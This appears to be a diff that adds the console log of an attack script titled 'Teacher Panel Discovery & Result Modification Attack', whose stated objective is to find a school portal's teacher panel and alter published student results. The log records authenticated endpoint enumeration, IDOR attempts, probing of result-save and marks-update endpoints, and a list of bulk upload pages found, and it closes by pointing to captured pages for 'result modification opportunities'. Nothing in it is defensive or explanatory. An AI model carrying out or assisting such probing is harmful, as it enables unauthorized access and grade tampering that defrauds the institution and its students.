@@ -1,0 +1,78 @@
+================================================================================
+[0;36mTeacher Panel Discovery & Result Modification Attack[0m
+================================================================================
+
+[1;33m[*] Objective: Find teacher panel and modify published results[0m
+
+[1;33m[*] Establishing authenticated session...[0m
+[0;32m[+] Session established[0m
+
+[1;33m[STEP 1] Enumerating Teacher & Result Management Endpoints[0m
+================================================================================
+
+[1;33m[*] Testing 50 potential endpoints...[0m
+
+
+[0;32m[*] Found 0 accessible endpoints[0m
+
+[1;33m[STEP 2] Analyzing Student Result Access[0m
+================================================================================
+
+[1;33m[*] Checking: /Student/Result[0m
+[1;33m[*] Checking: /Student/Results[0m
+[1;33m[*] Checking: /Student/Marks[0m
+[1;33m[*] Checking: /Student/Grade[0m
+[1;33m[*] Checking: /Student/Transcript[0m
+[0;36m[!] Page contains edit/modify references![0m
+
+[1;33m[*] Checking: /Report/AccademicTranscript/Index[0m
+[0;36m[!] Page contains edit/modify references![0m
+
+[1;33m[*] Checking: /Student/Evaluation/Index[0m
+[0;36m[!] Page contains edit/modify references![0m
+
+[1;33m[STEP 3] Testing IDOR in Result Modification[0m
+================================================================================
+
+[1;33m[*] Attempting to access/modify results via IDOR[0m
+
+
+[1;33m[STEP 4] Searching for Result Upload Forms[0m
+================================================================================
+
+[1;33m[*] Analyzing forms in accessible pages...[0m
+
+[1;33m[STEP 5] Attempting Direct Result Modification[0m
+================================================================================
+
+[1;33m[*] Testing direct result submission endpoints[0m
+
+[1;33m[*] Testing: /Result/Save[0m
+[1;33m[*] Testing: /Result/Submit[0m
+[1;33m[*] Testing: /Result/Update[0m
+[1;33m[*] Testing: /Marks/Save[0m
+[1;33m[*] Testing: /Marks/Submit[0m
+[1;33m[*] Testing: /Marks/Update[0m
+[1;33m[*] Testing: /api/result/update[0m
+[1;33m[*] Testing: /api/marks/save[0m
+
+[1;33m[STEP 6] Testing Bulk Result Upload[0m
+================================================================================
+
+[1;33m[*] Looking for CSV/Excel upload functionality[0m
+
+[0;32m[+] Found upload page: /Result/Upload[0m
+[0;32m[+] Found upload page: /Result/BulkUpload[0m
+[0;32m[+] Found upload page: /Result/Import[0m
+[0;32m[+] Found upload page: /Marks/Upload[0m
+[0;32m[+] Found upload page: /Marks/BulkUpload[0m
+[0;32m[+] Found upload page: /Marks/Import[0m
+
+================================================================================
+[0;36mTeacher Panel Discovery Complete[0m
+================================================================================
+
+[1;33m[*] Summary of accessible endpoints: 0[0m
+
+[1;33m[*] All captured pages saved to /tmp/teacher_endpoint_*.html[0m
+[1;33m[*] Review these files for result modification opportunities[0m
